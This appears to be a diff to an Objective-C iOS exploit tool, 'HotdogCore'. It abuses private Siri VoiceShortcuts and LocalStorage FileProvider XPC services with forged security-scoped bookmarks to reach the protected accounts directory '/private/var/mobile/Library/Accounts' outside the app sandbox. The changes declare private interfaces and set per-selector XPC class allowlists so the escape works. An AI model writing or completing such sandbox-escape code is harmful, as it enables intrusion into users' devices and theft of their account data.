@@ -1,6 +1,13 @@
 #import "HotdogCore.h"
 #import "FPSandboxingURLWrapper.h"
 
+// iOS SDK 不公开的 macOS 常量/接口，按私有声明使用（运行时存在）
+#define HotdogURLBookmarkCreationWithSecurityScope ((NSURLBookmarkCreationOptions)0x800)
+
+@interface NSXPCConnection (HotdogPrivate)
+- (instancetype)initWithMachServiceName:(NSString *)serviceName options:(NSXPCConnectionOptions)options;
+@end
+
 static NSString * const kSiriactionsService   = @"com.apple.siri.VoiceShortcuts.xpc";
 static NSString * const kLocalStorageProvider = @"com.apple.LocalStorage.FileProvider";
 static NSString * const kTargetPath           = @"/private/var/mobile/Library/Accounts";
@@ -114,7 +121,7 @@ static uint32_t HotdogBE32(const uint8_t *p) {
         [self log:[@"seed: " stringByAppendingString:url.absoluteString]];
         [url startAccessingSecurityScopedResource];
         NSError *err = nil;
-        NSData *bm = [url bookmarkDataWithOptions:NSURLBookmarkCreationWithSecurityScope
+        NSData *bm = [url bookmarkDataWithOptions:HotdogURLBookmarkCreationWithSecurityScope
                    includingResourceValuesForKeys:nil
                                     relativeToURL:nil
                                             error:&err];
@@ -241,8 +248,11 @@ static uint32_t HotdogBE32(const uint8_t *p) {
 
     NSXPCConnection *conn = [[NSXPCConnection alloc] initWithMachServiceName:kSiriactionsService options:0];
     NSXPCInterface *ifc = [NSXPCInterface interfaceWithProtocol:@protocol(VCVoiceShortcutManagerXPCInterface)];
-    ifc.classes = [NSSet setWithObjects:[FPSandboxingURLWrapper class], [NSURL class], [NSData class],
-                   [NSString class], [NSNumber class], [NSArray class], [NSDictionary class], [NSError class], nil];
+    NSSet *allowed = [NSSet setWithObjects:[FPSandboxingURLWrapper class], [NSURL class], [NSData class],
+                      [NSString class], [NSNumber class], [NSArray class], [NSDictionary class], [NSError class], nil];
+    SEL sel = @selector(resolveBookmarkData:completion:);
+    [ifc setClasses:allowed forSelector:sel argumentIndex:0 ofReply:NO];
+    [ifc setClasses:allowed forSelector:sel argumentIndex:0 ofReply:YES];
     conn.remoteObjectInterface = ifc;
     [conn resume];
     [self log:[@"已连接 " stringByAppendingString:kSiriactionsService]];
@@ -333,7 +343,13 @@ static uint32_t HotdogBE32(const uint8_t *p) {
     NSXPCConnection *conn = [[NSXPCConnection alloc] initWithMachServiceName:svc options:0];
     NSXPCInterface *ifc = numbers ? [NSXPCInterface interfaceWithProtocol:@protocol(HotdogLSNum)]
                                   : [NSXPCInterface interfaceWithProtocol:@protocol(HotdogLSStr)];
-    ifc.classes = [NSSet setWithObjects:[NSNumber class], [NSString class], [NSError class], nil];
+    NSSet *cls = [NSSet setWithObjects:[NSNumber class], [NSString class], [NSError class], nil];
+    SEL s1 = @selector(fsgetpath:completionHandler:);
+    SEL s2 = @selector(fsgetpath:completion:);
+    [ifc setClasses:cls forSelector:s1 argumentIndex:0 ofReply:NO];
+    [ifc setClasses:cls forSelector:s2 argumentIndex:0 ofReply:NO];
+    [ifc setClasses:cls forSelector:s1 argumentIndex:0 ofReply:YES];
+    [ifc setClasses:cls forSelector:s2 argumentIndex:0 ofReply:YES];
     conn.remoteObjectInterface = ifc;
     [conn resume];
 
